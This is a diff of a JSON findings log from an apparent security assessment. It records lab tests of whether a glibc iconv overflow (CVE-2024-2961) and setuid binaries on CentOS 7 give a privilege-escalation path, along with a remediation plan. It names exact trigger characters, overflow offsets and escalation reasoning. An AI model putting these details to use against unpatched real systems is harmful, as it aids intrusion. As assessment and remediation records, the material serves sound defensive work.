+            "ISO-2022-CN": {
+              "s": 188,
+              "d": 25,
+              "n": 0
+            },
+            "ISO-2022-CN-EXT": {
+              "s": 188,
+              "d": 25,
+              "n": 0
+            },
+            "UTF-16LE/BE/UCS-2BE": {
+              "n": 0
+            },
+            "EBCDIC-CP-US": {
+              "n": 0
+            }
+          }
+        },
+        "cve_2024_2961": "fixed in glibc 2.17-326.el7_9.3 (RHEL-31803, 2024-04-16); glibc 2.17 dcigettext conversion block keeps 8-byte (sizeof(size_t)) tail slack (outend = freemem + freemem_size - 8, realloc on FULL_OUTPUT); older target glibc (e.g. 2.17-317) would be unpatched but untested",
+        "setuid_inventory": [
+          "chage",
+          "chfn",
+          "chsh",
+          "gpasswd",
+          "mount",
+          "newgrp",
+          "passwd",
+          "su",
+          "umount",
+          "write",
+          "dbus-daemon-launch-helper",
+          "utempter",
+          "pam_timestamp_check",
+          "unix_chkpwd"
+        ],
+        "no_polkit_no_sudo": true,
+        "kernel_lpe": "not testable in container (shares VPS 6.x kernel); 3.10 candidates need userns/caps/root-in-ns or newer kernels per public info; target kernel build unknown"
+      },
+      "conclusion": "CVE-2026-136270 remains leak/crash-only on CentOS 7 stock setuid (no reachable %n write primitive); stage II has no usable chain from local evidence; stage I (worker system()) stands but target config does not match (REPORT §3.13)",
+      "evidence": [
+        "phase10_tx/c7lab/evidence/stage2_scan_result.json",
+        "phase10_tx/c7lab/evidence/stage2_scan_result.log",
+        "phase10_tx/c7lab/evidence/stage2_warn_sites_all.json",
+        "phase10_tx/c7lab/evidence/stage2_sink_stats.json",
+        "phase10_tx/c7lab/evidence/stage2_xref_result.json",
+        "phase10_tx/c7lab/evidence/stage2_setuid_probe.txt",
+        "phase10_tx/c7lab/evidence/stage2_dyn_demo.txt"
+      ],
+      "scripts": [
+        "phase10_tx/c7lab/scripts/stage2/extract_mo_all.py",
+        "phase10_tx/c7lab/scripts/stage2/scan_iconv.py",
+        "phase10_tx/c7lab/scripts/stage2/warn_sites.py",
+        "phase10_tx/c7lab/scripts/stage2/sink_conv.py",
+        "phase10_tx/c7lab/scripts/stage2/xref_scan.py",
+        "phase10_tx/c7lab/scripts/stage2/probe_setuid.sh",
+        "phase10_tx/c7lab/scripts/stage2/dyn_demo.sh"
+      ]
+    },
+    {
+      "id": "PH10-STAGE2-02",
+      "title": "CVE-2024-2961 x OUTPUT_CHARSET closure: unpatched glibc 2.17-317 (fresh centos:7) ISO-2022-CN-EXT converter has a 3-byte OOB write (SS2 U+4E0F -> 24 2a 48, SS3 U+3400 -> 24 2b 4c) at outptr=outend-1, but glibc gettext conversion loop (dcigettext.c, 4080-byte block, outend = freemem+freemem_size-8) absorbs it inside the block (offsets 4072..4074, beyond-block canary intact) and retries after realloc; patched 2.17-326.el7_9.3 has no overflow; setuid binaries do not import iconv -> no stage-II write primitive",
+      "ts_utc": "2026-12-18T02:36Z/02:45Z",
+      "target_requests": 0,
+      "writes": "none on target; local containers c7old (centos:7, glibc 2.17-317) and c7nginx (2.17-326.el7_9.3) on VPS 104.248.156.75 only",
+      "lab": {
+        "unpatched": {
+          "container": "c7old (docker run centos:7)",
+          "glibc": "glibc-2.17-317.el7.x86_64",
+          "raw_iconv_SS2": "written=4099 for N=4096; canary 24 2a 48 (3-byte OOB)",
+          "raw_iconv_SS3": "written=4099; canary 24 2b 4c",
+          "gettext_like_round1": "outend_off=4072, outptr_off=4075; overflow bytes 24 2a 48 at block offsets 4072..4074 (inside 4080 block); beyond-block canary cc x8 intact",
+          "gettext_like_round2": "realloc to 8160 -> ret=0 outptr_off=4079"
+        },
+        "patched": {
+          "container": "c7nginx",
+          "glibc": "glibc-2.17-326.el7_9.3.x86_64",
+          "raw_iconv": "written=4095, canary intact",
+          "gettext_like": "no overflow, clean"
+        },
+        "trigger_chars": {
+          "SS2": "U+4E0F -> 1b 24 2a 48 1b 4e",
+          "SS3": "U+3400 -> 1b 24 2b 4c 1b 4f"
+        },
+        "root_cause": "iso-2022-cn-ext.c SS2/SS3 escape-sequence writes (4 bytes) lack the outptr+4>outend check present in the SO branch; loop.c only guarantees MIN_NEEDED_OUTPUT=1 byte -> max 3-byte overflow",
+        "why_not_exploitable_via_gettext": "dcigettext.c conversion block keeps sizeof(size_t)=8 tail slack (outend = freemem + freemem_size - 8) and realloc/restarts on FULL_OUTPUT; 3-byte overflow stays inside the block; no setuid binary imports iconv directly"
+      },
+      "conclusion": "CVE-2024-2961 lead closed: reachable via OUTPUT_CHARSET on unpatched glibc 2.17 but absorbed by gettext slack; not a stage-II write primitive",
+      "evidence": [
+        "phase10_tx/c7lab/evidence/stage2_cve2961_glibc317_unpatched.txt",
+        "phase10_tx/c7lab/evidence/stage2_cve2961_glibc326_patched.txt"
+      ],
+      "scripts": [
+        "phase10_tx/c7lab/scripts/stage2/cve2961_probe.c"
+      ]
+    },
+    {
+      "id": "PH10-REMEDIATION-01",
+      "title": "tx line formal remediation deliverable REMEDIATION_TX.md: P0-P3 prioritized checklist (TX-01/TX-02/PH10-MSG-INJ-01, PH10-01 nginx upgrade, TX-03/05, PB>=0.39.7, SSH/TLS), residual cleanup list, 16 regression assertions, stage I/II status",
+      "ts_utc": "2026-12-18T02:40:21Z",
+      "target_requests": 0,
+      "writes": "none on target; local document only",
+      "deliverable": "phase10_tx/REMEDIATION_TX.md",
+      "bytes": 28751,
+      "priority_map": {
+        "P0": [
+          "TX-01",
+          "PH10-MSG-INJ-01",
+          "PH10-MSG-IMPACT-01",
+          "TX-02",
+          "PH10-01"
+        ],
+        "P1": [
+          "TX-03",
+          "TX-05",
+          "CVE-PB-01",
+          "PH10-04",
+          "PH10-03",
+          "TX-06"
+        ],
+        "P2": [
+          "TX-04",
+          "TX-OBS-4",
+          "attachments/privacy",
+          "TLS",
+          "rate-limit/audit"
+        ],
+        "P3": [
+          "guest-token-model",
+          "gateway-authoritative-scoping",
+          "PB-rules",
+          "admin-isolation",
+          "EOL-migration",
+          "key-rotation"
+        ]
+      },
+      "residual_cleanup": {
+        "visitors": [
+          "wvnj5nfobf3u6j2",
+          "7dhzvvyjownn8lw"
+        ],
+        "tickets": [
+          "gupwc8nxd7y87t1",
+          "93gfmexo7i1099s"
+        ],
+        "messages": 9,
+        "uploads": 7
+      },
+      "regression_assertions": 16,
+      "covers": [
+        "TX-01",
+        "TX-02",
+        "TX-03",
+        "TX-04",
+        "TX-05",
+        "TX-06",
+        "CVE-PB-01",
+        "CVE-PB-02",
+        "PH10-01",
+        "PH10-02",
+        "PH10-03",
+        "PH10-04",
+        "PH10-05",
+        "PH10-MSG-INJ-01",
+        "PH10-MSG-IMPACT-01",
+        "PH10-ROUTEDIFF-01",
+        "PH10-ONLINE-TRIGGER-01",
+        "PH10-RIFT-LAB-01",
+        "PH10-STAGE2-01",
+        "PH10-STAGE2-02"
+      ],
+      "status": "DELIVERED"
     }
   ]
 }
